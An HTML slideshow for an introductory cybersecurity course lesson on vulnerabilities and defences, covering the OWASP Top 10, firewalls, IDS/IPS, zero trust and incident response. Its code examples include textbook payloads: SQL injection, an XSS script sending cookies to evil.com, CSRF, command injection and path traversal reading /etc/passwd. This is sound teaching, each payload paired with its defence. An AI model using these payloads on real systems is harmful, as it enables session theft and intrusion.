@@ -1,0 +1,501 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Day 8: Vulnerabilities & Defense - Theory</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background: #1a1a2e; min-height: 100vh; padding: 20px; color: #ddd; }
+        .container { max-width: 900px; margin: 0 auto; }
+        .header { text-align: center; margin-bottom: 30px; }
+        .header h1 { color: #00d4ff; font-size: 2.5em; margin-bottom: 10px; }
+        .header p { color: #aaa; font-size: 1.1em; }
+        .badge { display: inline-block; background: #00d4ff; color: #1a1a2e; padding: 4px 14px; border-radius: 20px; font-size: 0.85em; font-weight: bold; margin-bottom: 10px; }
+        .slideshow-container { position: relative; background: #0f3460; border-radius: 10px; overflow: hidden; box-shadow: 0 10px 40px rgba(0, 212, 255, 0.2); margin-bottom: 30px; }
+        .slide { display: none; padding: 60px 40px; text-align: left; min-height: 500px; animation: fadeIn 0.5s; }
+        .slide.active { display: block; }
+        @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+        .slide h2 { color: #00d4ff; font-size: 2em; margin-bottom: 20px; border-bottom: 3px solid #00d4ff; padding-bottom: 15px; }
+        .slide h3 { color: #ff006e; font-size: 1.5em; margin-top: 20px; margin-bottom: 15px; }
+        .slide p, .slide li { font-size: 1.1em; line-height: 1.8; margin-bottom: 15px; color: #e0e0e0; }
+        .slide ul, .slide ol { margin-left: 30px; }
+        .slide li { margin-bottom: 10px; }
+        .analogy-box { background: #1a1a2e; border-left: 5px solid #ff006e; padding: 20px; margin: 20px 0; border-radius: 5px; }
+        .analogy-box strong { color: #ff006e; }
+        .example-box { background: #1a1a2e; border-left: 5px solid #00d4ff; padding: 20px; margin: 20px 0; border-radius: 5px; }
+        .example-box strong { color: #00d4ff; }
+        .key-takeaway { background: #ff006e; color: white; padding: 20px; border-radius: 5px; margin: 20px 0; font-weight: bold; }
+        .code-block { background: #000; color: #0f0; padding: 15px; border-radius: 5px; font-family: 'Courier New', monospace; margin: 15px 0; overflow-x: auto; }
+        .warning-box { background: #1a1a2e; border-left: 5px solid #ffaa00; padding: 20px; margin: 20px 0; border-radius: 5px; }
+        .warning-box strong { color: #ffaa00; }
+        .defense-box { background: #1a1a2e; border-left: 5px solid #00ff88; padding: 20px; margin: 20px 0; border-radius: 5px; }
+        .defense-box strong { color: #00ff88; }
+        .controls { display: flex; justify-content: space-between; align-items: center; padding: 20px; background: #16213e; border-radius: 10px; }
+        button { background: #00d4ff; color: #1a1a2e; border: none; padding: 12px 25px; font-size: 1em; border-radius: 5px; cursor: pointer; transition: all 0.3s ease; font-weight: bold; }
+        button:hover { background: #ff006e; color: white; }
+        button:disabled { background: #666; cursor: not-allowed; opacity: 0.5; }
+        .slide-counter { color: #00d4ff; font-size: 1.1em; font-weight: bold; }
+        .progress-bar { width: 100%; height: 5px; background: #333; border-radius: 5px; overflow: hidden; margin-bottom: 20px; }
+        .progress-fill { height: 100%; background: linear-gradient(90deg, #00d4ff, #ff006e); transition: width 0.3s ease; }
+        .back-link { display: inline-block; margin-bottom: 20px; color: #00d4ff; text-decoration: none; font-size: 1em; transition: all 0.3s ease; }
+        .back-link:hover { color: #ff006e; margin-left: 10px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <a href="../../index.html" class="back-link">← Back to Home</a>
+        
+        <div class="header">
+            <span class="badge">THEORY</span>
+            <h1>⚔️ Day 8: Vulnerabilities & Defense</h1>
+            <p>How Systems Break & How We Protect Them — Attack and Defense Theory</p>
+        </div>
+        
+        <div class="progress-bar">
+            <div class="progress-fill" id="progressFill"></div>
+        </div>
+        
+        <div class="slideshow-container">
+            <!-- Slide 1 -->
+            <div class="slide active">
+                <h2>Slide 1: Welcome — Breaking & Protecting Systems</h2>
+                <p>Today we cover both sides of the coin: how attackers exploit vulnerabilities, and how defenders build layers of protection.</p>
+                <div class="analogy-box">
+                    <strong>🎯 The Core Idea:</strong> Every system has weaknesses. Attackers find them. Defenders patch them. The one who moves faster wins. Understanding both sides makes you a complete cybersecurity professional.
+                </div>
+                <p>We'll cover the <strong>OWASP Top 10</strong>, common vulnerability classes, and the defense mechanisms that counter each one.</p>
+            </div>
+
+            <!-- Slide 2 -->
+            <div class="slide">
+                <h2>Slide 2: OWASP Top 10 — The Most Critical Web Risks</h2>
+                <p>The <strong>OWASP (Open Web Application Security Project) Top 10</strong> is the industry standard list of the most critical web application security risks.</p>
+                <ol>
+                    <li><strong>Broken Access Control</strong> — Users accessing unauthorized resources</li>
+                    <li><strong>Cryptographic Failures</strong> — Weak or missing encryption</li>
+                    <li><strong>Injection</strong> — SQL, NoSQL, OS, LDAP injection</li>
+                    <li><strong>Insecure Design</strong> — Flawed architecture from the start</li>
+                    <li><strong>Security Misconfiguration</strong> — Default credentials, open ports</li>
+                    <li><strong>Vulnerable Components</strong> — Using outdated libraries</li>
+                    <li><strong>Auth Failures</strong> — Broken authentication/session management</li>
+                    <li><strong>Data Integrity Failures</strong> — Insecure deserialization, CI/CD</li>
+                    <li><strong>Logging Failures</strong> — Insufficient monitoring</li>
+                    <li><strong>SSRF</strong> — Server-Side Request Forgery</li>
+                </ol>
+            </div>
+
+            <!-- Slide 3 -->
+            <div class="slide">
+                <h2>Slide 3: SQL Injection (SQLi)</h2>
+                <p><strong>SQL Injection</strong> occurs when user input is inserted directly into SQL queries without sanitization.</p>
+                <div class="code-block">
+-- Normal login query:
+SELECT * FROM users WHERE username='admin' AND password='pass123'
+
+-- Attacker enters: ' OR '1'='1' --
+SELECT * FROM users WHERE username='' OR '1'='1' --' AND password=''
+-- Result: Returns ALL users! Attacker is logged in.
+                </div>
+                <h3>Impact:</h3>
+                <ul>
+                    <li>Read entire database (passwords, credit cards, PII)</li>
+                    <li>Modify or delete data</li>
+                    <li>Execute OS commands on the database server</li>
+                </ul>
+                <div class="defense-box">
+                    <strong>🛡️ Defense:</strong> Use parameterized queries (prepared statements). NEVER concatenate user input into SQL strings. Use ORM frameworks.
+                </div>
+            </div>
+
+            <!-- Slide 4 -->
+            <div class="slide">
+                <h2>Slide 4: Cross-Site Scripting (XSS)</h2>
+                <p><strong>XSS</strong> allows attackers to inject malicious JavaScript into web pages viewed by other users.</p>
+                <h3>Three Types:</h3>
+                <ul>
+                    <li><strong>Stored XSS:</strong> Script saved in database (e.g., forum comment). Executes for every user who views the page.</li>
+                    <li><strong>Reflected XSS:</strong> Script embedded in URL parameter. Executes when victim clicks the crafted link.</li>
+                    <li><strong>DOM-based XSS:</strong> Script modifies the page's DOM directly in the browser — never touches the server.</li>
+                </ul>
+                <div class="code-block">
+&lt;!-- Attacker posts this as a comment: --&gt;
+&lt;script&gt;document.location='http://evil.com/steal?c='+document.cookie&lt;/script&gt;
+
+&lt;!-- Every user who reads the comment has their cookies stolen! --&gt;
+                </div>
+                <div class="defense-box">
+                    <strong>🛡️ Defense:</strong> Output encoding (escape HTML entities), Content Security Policy (CSP) headers, input validation, HttpOnly cookies.
+                </div>
+            </div>
+
+            <!-- Slide 5 -->
+            <div class="slide">
+                <h2>Slide 5: CSRF & Command Injection</h2>
+                <h3>CSRF — Cross-Site Request Forgery</h3>
+                <p>Tricks a logged-in user's browser into making unwanted requests to a site they're authenticated on.</p>
+                <div class="code-block">
+&lt;!-- Hidden on attacker's page: --&gt;
+&lt;img src="https://bank.com/transfer?to=attacker&amp;amount=10000"&gt;
+&lt;!-- Victim's browser sends the request with their auth cookies! --&gt;
+                </div>
+                <div class="defense-box">
+                    <strong>🛡️ Defense:</strong> CSRF tokens (unique per form), SameSite cookie attribute, verify Origin/Referer headers.
+                </div>
+                <h3>Command Injection</h3>
+                <p>User input is passed to system shell commands without sanitization.</p>
+                <div class="code-block">
+# App runs: ping [user_input]
+# Attacker enters: 8.8.8.8; cat /etc/passwd
+# Server executes: ping 8.8.8.8; cat /etc/passwd
+                </div>
+                <div class="defense-box">
+                    <strong>🛡️ Defense:</strong> Never pass user input to shell commands. Use language-specific APIs instead of system calls.
+                </div>
+            </div>
+
+            <!-- Slide 6 -->
+            <div class="slide">
+                <h2>Slide 6: Buffer Overflow & Path Traversal</h2>
+                <h3>Buffer Overflow</h3>
+                <p>Writing more data than a buffer can hold, overwriting adjacent memory — potentially executing arbitrary code.</p>
+                <ul>
+                    <li>Common in C/C++ programs that don't check input length</li>
+                    <li>Attacker overwrites the return address on the stack</li>
+                    <li>Program jumps to attacker's shellcode</li>
+                </ul>
+                <div class="warning-box">
+                    <strong>⚠️ Real Impact:</strong> The Morris Worm (1988), Code Red, Heartbleed — all exploited buffer overflows. Still one of the most dangerous vulnerability classes.
+                </div>
+                <h3>Path Traversal (Directory Traversal)</h3>
+                <div class="code-block">
+# Normal request:
+GET /files?name=report.pdf
+
+# Attack:
+GET /files?name=../../../etc/passwd
+# Server returns the system password file!
+                </div>
+                <div class="defense-box">
+                    <strong>🛡️ Defense:</strong> Buffer overflow → use memory-safe languages (Rust, Go) or bounds checking. Path traversal → validate/sanitize file paths, use chroot jails.
+                </div>
+            </div>
+
+            <!-- Slide 7 -->
+            <div class="slide">
+                <h2>Slide 7: More Attack Classes</h2>
+                <h3>Insecure Deserialization</h3>
+                <ul>
+                    <li>Attacker modifies serialized objects to execute code when deserialized</li>
+                    <li>Common in Java, PHP, Python pickle</li>
+                </ul>
+                <h3>XXE Injection</h3>
+                <ul>
+                    <li>Exploits XML parsers that process external entity references</li>
+                    <li>Can read local files, perform SSRF, cause DoS</li>
+                </ul>
+                <h3>Race Conditions & Timing Attacks</h3>
+                <ul>
+                    <li><strong>Race condition:</strong> Two processes access shared resource simultaneously — unexpected behavior</li>
+                    <li><strong>Timing attack:</strong> Measuring response times reveals information (e.g., password character-by-character)</li>
+                </ul>
+                <h3>Logic Flaws</h3>
+                <ul>
+                    <li>Application works as coded, but the logic itself is wrong</li>
+                    <li>Example: price manipulation, skipping steps in checkout, negative quantities</li>
+                </ul>
+            </div>
+
+            <!-- Slide 8 -->
+            <div class="slide">
+                <h2>Slide 8: Man-in-the-Middle & Privilege Escalation</h2>
+                <h3>MITM — Man-in-the-Middle Attack</h3>
+                <p>Attacker positions themselves between two communicating parties, intercepting and potentially modifying traffic.</p>
+                <ul>
+                    <li><strong>ARP Spoofing:</strong> Redirects local network traffic through attacker</li>
+                    <li><strong>DNS Spoofing:</strong> Redirects domain resolution to attacker's server</li>
+                    <li><strong>SSL Stripping:</strong> Downgrades HTTPS to HTTP</li>
+                    <li><strong>Evil Twin WiFi:</strong> Fake access point that mimics a legitimate one</li>
+                </ul>
+                <h3>Privilege Escalation</h3>
+                <ul>
+                    <li><strong>Horizontal:</strong> Accessing another user's account at the same privilege level</li>
+                    <li><strong>Vertical:</strong> Gaining higher privileges (user → admin → root)</li>
+                    <li>Exploits: SUID binaries, kernel vulnerabilities, misconfigured sudo, weak file permissions</li>
+                </ul>
+                <div class="defense-box">
+                    <strong>🛡️ Defense:</strong> HTTPS everywhere, HSTS headers, certificate pinning, principle of least privilege, regular patching.
+                </div>
+            </div>
+
+            <!-- Slide 9 -->
+            <div class="slide">
+                <h2>Slide 9: Defense in Depth</h2>
+                <p><strong>Defense in Depth</strong> means layering multiple security controls so that if one fails, others still protect the system.</p>
+                <div class="diagram-box" style="background: #16213e; border: 2px solid #00d4ff; padding: 20px; border-radius: 10px; margin: 15px 0; text-align: center;">
+                    <svg width="400" height="200" viewBox="0 0 400 200">
+                        <ellipse cx="200" cy="100" rx="190" ry="90" fill="none" stroke="#ff006e" stroke-width="2"/>
+                        <text x="200" y="25" fill="#ff006e" text-anchor="middle" font-size="12">Perimeter (Firewall, WAF)</text>
+                        <ellipse cx="200" cy="100" rx="150" ry="70" fill="none" stroke="#ffaa00" stroke-width="2"/>
+                        <text x="200" y="50" fill="#ffaa00" text-anchor="middle" font-size="12">Network (IDS/IPS, Segmentation)</text>
+                        <ellipse cx="200" cy="100" rx="110" ry="50" fill="none" stroke="#00d4ff" stroke-width="2"/>
+                        <text x="200" y="75" fill="#00d4ff" text-anchor="middle" font-size="12">Application (Input Validation, Auth)</text>
+                        <ellipse cx="200" cy="100" rx="70" ry="30" fill="none" stroke="#00ff88" stroke-width="2"/>
+                        <text x="200" y="105" fill="#00ff88" text-anchor="middle" font-size="12">Data (Encryption, Access Control)</text>
+                    </svg>
+                </div>
+                <div class="analogy-box">
+                    <strong>🏰 Castle Analogy:</strong> A castle has a moat (firewall), walls (IDS), guards (authentication), and a vault (encryption). Breaching one layer doesn't give access to the treasure.
+                </div>
+            </div>
+
+            <!-- Slide 10 -->
+            <div class="slide">
+                <h2>Slide 10: Firewalls — Stateful vs Stateless</h2>
+                <p>A <strong>firewall</strong> monitors and controls incoming/outgoing network traffic based on security rules.</p>
+                <h3>Stateless Firewall:</h3>
+                <ul>
+                    <li>Examines each packet independently</li>
+                    <li>Filters based on source/destination IP, port, protocol</li>
+                    <li>Fast but dumb — doesn't understand connections</li>
+                </ul>
+                <h3>Stateful Firewall:</h3>
+                <ul>
+                    <li>Tracks the state of active connections</li>
+                    <li>Knows if a packet belongs to an established session</li>
+                    <li>Can block packets that don't match a valid connection state</li>
+                </ul>
+                <div class="code-block">
+# iptables example (Linux firewall):
+iptables -A INPUT -p tcp --dport 22 -j ACCEPT    # Allow SSH
+iptables -A INPUT -p tcp --dport 80 -j ACCEPT    # Allow HTTP
+iptables -A INPUT -j DROP                          # Block everything else
+                </div>
+            </div>
+
+            <!-- Slide 11 -->
+            <div class="slide">
+                <h2>Slide 11: IDS & IPS — Detecting & Preventing Intrusions</h2>
+                <h3>IDS — Intrusion Detection System</h3>
+                <ul>
+                    <li><strong>Passive:</strong> Monitors traffic and raises alerts — does NOT block</li>
+                    <li><strong>Signature-based:</strong> Matches known attack patterns (like antivirus)</li>
+                    <li><strong>Anomaly-based:</strong> Detects deviations from normal behavior (AI/ML)</li>
+                    <li>Example tool: <strong>Snort</strong></li>
+                </ul>
+                <h3>IPS — Intrusion Prevention System</h3>
+                <ul>
+                    <li><strong>Active:</strong> Sits inline and can block malicious traffic in real-time</li>
+                    <li>Same detection methods as IDS, but takes action</li>
+                    <li>Risk: false positives can block legitimate traffic</li>
+                </ul>
+                <div class="analogy-box">
+                    <strong>🔔 Analogy:</strong> IDS = security camera with alarm (alerts you). IPS = security guard (physically stops the intruder).
+                </div>
+            </div>
+
+            <!-- Slide 12 -->
+            <div class="slide">
+                <h2>Slide 12: WAF & VPN</h2>
+                <h3>WAF — Web Application Firewall</h3>
+                <ul>
+                    <li>Operates at Layer 7 (Application) — understands HTTP/HTTPS</li>
+                    <li>Blocks SQL injection, XSS, CSRF, and other web attacks</li>
+                    <li>Examples: Cloudflare WAF, AWS WAF, ModSecurity</li>
+                    <li>Uses rules + machine learning to detect malicious requests</li>
+                </ul>
+                <h3>VPN — Virtual Private Network</h3>
+                <ul>
+                    <li>Creates an encrypted tunnel between your device and a VPN server</li>
+                    <li>Hides your real IP address from websites</li>
+                    <li>Protects traffic on untrusted networks (public WiFi)</li>
+                    <li>Protocols: WireGuard (modern, fast), OpenVPN (mature), IPsec</li>
+                </ul>
+                <div class="warning-box">
+                    <strong>⚠️ VPN Myth:</strong> A VPN does NOT make you anonymous or unhackable. It encrypts your connection to the VPN server — but the VPN provider can still see your traffic.
+                </div>
+            </div>
+
+            <!-- Slide 13 -->
+            <div class="slide">
+                <h2>Slide 13: Zero Trust Architecture</h2>
+                <p><strong>Zero Trust</strong> = "Never trust, always verify." No user, device, or network is trusted by default — even inside the corporate network.</p>
+                <h3>Core Principles:</h3>
+                <ul>
+                    <li><strong>Verify explicitly:</strong> Authenticate and authorize every request</li>
+                    <li><strong>Least privilege:</strong> Give minimum access needed for the task</li>
+                    <li><strong>Assume breach:</strong> Design as if attackers are already inside</li>
+                    <li><strong>Micro-segmentation:</strong> Divide networks into small isolated zones</li>
+                </ul>
+                <div class="analogy-box">
+                    <strong>🏢 Old Model (Castle & Moat):</strong> Hard shell, soft inside. Once past the firewall, full access.<br><br>
+                    <strong>🔐 Zero Trust:</strong> Every door is locked. Every person shows ID at every door. Even employees are verified constantly.
+                </div>
+            </div>
+
+            <!-- Slide 14 -->
+            <div class="slide">
+                <h2>Slide 14: Input Validation & Security Headers</h2>
+                <h3>Input Validation & Sanitization</h3>
+                <ul>
+                    <li><strong>Whitelist approach:</strong> Only allow expected characters/formats</li>
+                    <li><strong>Reject, don't sanitize:</strong> If input looks suspicious, reject it entirely</li>
+                    <li><strong>Server-side validation:</strong> Client-side can be bypassed — always validate on server</li>
+                    <li><strong>Output encoding:</strong> Encode data before rendering in HTML, JS, SQL</li>
+                </ul>
+                <h3>Security Headers:</h3>
+                <div class="code-block">
+Content-Security-Policy: default-src 'self'     # Block inline scripts
+X-Frame-Options: DENY                            # Prevent clickjacking
+X-Content-Type-Options: nosniff                  # Prevent MIME sniffing
+Strict-Transport-Security: max-age=31536000      # Force HTTPS (HSTS)
+X-XSS-Protection: 1; mode=block                  # Legacy XSS filter
+                </div>
+            </div>
+
+            <!-- Slide 15 -->
+            <div class="slide">
+                <h2>Slide 15: Multi-Factor Authentication (MFA)</h2>
+                <p><strong>MFA</strong> requires two or more verification factors to prove identity.</p>
+                <h3>The Three Factors:</h3>
+                <ul>
+                    <li><strong>Something you know:</strong> Password, PIN, security question</li>
+                    <li><strong>Something you have:</strong> Phone (OTP), hardware key (YubiKey), smart card</li>
+                    <li><strong>Something you are:</strong> Fingerprint, face scan, retina scan</li>
+                </ul>
+                <h3>MFA Strength Ranking:</h3>
+                <ul>
+                    <li><strong>Strongest:</strong> Hardware security keys (FIDO2/WebAuthn) — phishing-resistant</li>
+                    <li><strong>Good:</strong> Authenticator apps (TOTP — Google/Microsoft Authenticator)</li>
+                    <li><strong>Weak:</strong> SMS OTP — vulnerable to SIM swapping</li>
+                </ul>
+                <div class="key-takeaway">
+                    Even a compromised password is useless if the attacker doesn't have the second factor. MFA blocks 99.9% of automated attacks.
+                </div>
+            </div>
+
+            <!-- Slide 16 -->
+            <div class="slide">
+                <h2>Slide 16: Antivirus, EDR & Endpoint Security</h2>
+                <h3>Traditional Antivirus</h3>
+                <ul>
+                    <li>Signature-based detection — matches known malware fingerprints</li>
+                    <li>Effective against known threats, blind to zero-days</li>
+                    <li>Scans files, emails, downloads</li>
+                </ul>
+                <h3>EDR — Endpoint Detection & Response</h3>
+                <ul>
+                    <li>Monitors endpoint behavior in real-time (processes, file changes, network connections)</li>
+                    <li>Uses behavioral analysis and AI — detects unknown threats</li>
+                    <li>Provides incident response capabilities (isolate endpoint, kill process)</li>
+                    <li>Examples: CrowdStrike Falcon, Microsoft Defender for Endpoint, SentinelOne</li>
+                </ul>
+                <div class="example-box">
+                    <strong>🔍 EDR vs AV:</strong> Antivirus = "Is this file known to be bad?" EDR = "Is this program behaving suspiciously?" EDR catches attacks that antivirus misses.
+                </div>
+            </div>
+
+            <!-- Slide 17 -->
+            <div class="slide">
+                <h2>Slide 17: Logging, Monitoring & SIEM</h2>
+                <h3>Why Logging Matters:</h3>
+                <ul>
+                    <li>If you can't see it, you can't defend against it</li>
+                    <li>Average time to detect a breach: <strong>197 days</strong> (IBM 2023)</li>
+                    <li>Proper logging reduces detection time from months to hours</li>
+                </ul>
+                <h3>SIEM — Security Information and Event Management</h3>
+                <ul>
+                    <li>Aggregates logs from all sources (servers, firewalls, endpoints, apps)</li>
+                    <li>Correlates events to detect complex attack patterns</li>
+                    <li>Generates alerts and dashboards for SOC analysts</li>
+                    <li>Examples: Splunk, Microsoft Sentinel, Elastic SIEM, IBM QRadar</li>
+                </ul>
+                <div class="analogy-box">
+                    <strong>📹 Analogy:</strong> Logs are security cameras. SIEM is the control room that watches all cameras simultaneously and sounds the alarm when something looks wrong.
+                </div>
+            </div>
+
+            <!-- Slide 18 -->
+            <div class="slide">
+                <h2>Slide 18: Ethical Hacking & Penetration Testing</h2>
+                <p><strong>Ethical hacking</strong> = authorized attempts to break into systems to find vulnerabilities before attackers do.</p>
+                <h3>Pen Test Methodology:</h3>
+                <ol>
+                    <li><strong>Planning:</strong> Define scope, rules of engagement, get written authorization</li>
+                    <li><strong>Reconnaissance:</strong> Gather information (OSINT, scanning)</li>
+                    <li><strong>Vulnerability Analysis:</strong> Identify weaknesses</li>
+                    <li><strong>Exploitation:</strong> Attempt to exploit vulnerabilities</li>
+                    <li><strong>Post-Exploitation:</strong> Assess impact, pivot, escalate</li>
+                    <li><strong>Reporting:</strong> Document findings, provide remediation advice</li>
+                </ol>
+                <div class="key-takeaway">
+                    Always get written authorization before testing. Unauthorized testing is a crime — even with good intentions.
+                </div>
+            </div>
+
+            <!-- Slide 19 -->
+            <div class="slide">
+                <h2>Slide 19: Incident Response & Bug Bounties</h2>
+                <h3>Incident Response Steps:</h3>
+                <ol>
+                    <li><strong>Preparation:</strong> Have a plan, tools, and team ready</li>
+                    <li><strong>Identification:</strong> Detect and confirm the incident</li>
+                    <li><strong>Containment:</strong> Isolate affected systems to prevent spread</li>
+                    <li><strong>Eradication:</strong> Remove the threat (malware, backdoors)</li>
+                    <li><strong>Recovery:</strong> Restore systems to normal operation</li>
+                    <li><strong>Lessons Learned:</strong> Post-mortem analysis to improve defenses</li>
+                </ol>
+                <h3>Bug Bounty Platforms:</h3>
+                <ul>
+                    <li><strong>HackerOne:</strong> Largest platform. PayPal, Uber, GitHub programs</li>
+                    <li><strong>Bugcrowd:</strong> Second largest. Tesla, Mastercard programs</li>
+                    <li>Top hunters earn $100K–$1M+/year finding critical vulnerabilities</li>
+                </ul>
+            </div>
+
+            <!-- Slide 20 -->
+            <div class="slide">
+                <h2>Slide 20: Summary — Attack & Defense</h2>
+                <div class="key-takeaway">✅ OWASP Top 10 defines the most critical web risks — SQLi, XSS, CSRF remain the most common</div>
+                <div class="key-takeaway">✅ Defense in Depth = multiple layers. No single control is enough.</div>
+                <div class="key-takeaway">✅ Firewalls, IDS/IPS, WAF protect at different layers (network, transport, application)</div>
+                <div class="key-takeaway">✅ Zero Trust: Never trust, always verify. MFA blocks 99.9% of automated attacks.</div>
+                <div class="key-takeaway">✅ SIEM + logging = visibility. Without logs, you're flying blind.</div>
+                <p style="margin-top: 30px; text-align: center;">
+                    <strong>🎓 Theory complete! Next 3 days are all HANDS-ON — Day 9 starts with Networking Practical Lab!</strong>
+                </p>
+            </div>
+        </div>
+        
+        <div class="controls">
+            <button onclick="previousSlide()" id="prevBtn">← Previous</button>
+            <span class="slide-counter"><span id="currentSlide">1</span> / 20</span>
+            <button onclick="nextSlide()" id="nextBtn">Next →</button>
+        </div>
+    </div>
+    
+    <script>
+        let currentSlide = 1;
+        const totalSlides = 20;
+        function showSlide(n) {
+            const slides = document.querySelectorAll('.slide');
+            if (n > totalSlides) currentSlide = totalSlides;
+            if (n < 1) currentSlide = 1;
+            slides.forEach(slide => slide.classList.remove('active'));
+            slides[currentSlide - 1].classList.add('active');
+            document.getElementById('currentSlide').textContent = currentSlide;
+            document.getElementById('prevBtn').disabled = currentSlide === 1;
+            document.getElementById('nextBtn').disabled = currentSlide === totalSlides;
+            document.getElementById('progressFill').style.width = (currentSlide / totalSlides) * 100 + '%';
+        }
+        function nextSlide() { currentSlide++; showSlide(currentSlide); }
+        function previousSlide() { currentSlide--; showSlide(currentSlide); }
+        document.addEventListener('keydown', (e) => {
+            if (e.key === 'ArrowRight') nextSlide();
+            if (e.key === 'ArrowLeft') previousSlide();
+        });
+        showSlide(currentSlide);
+    </script>
+</body>
+</html>
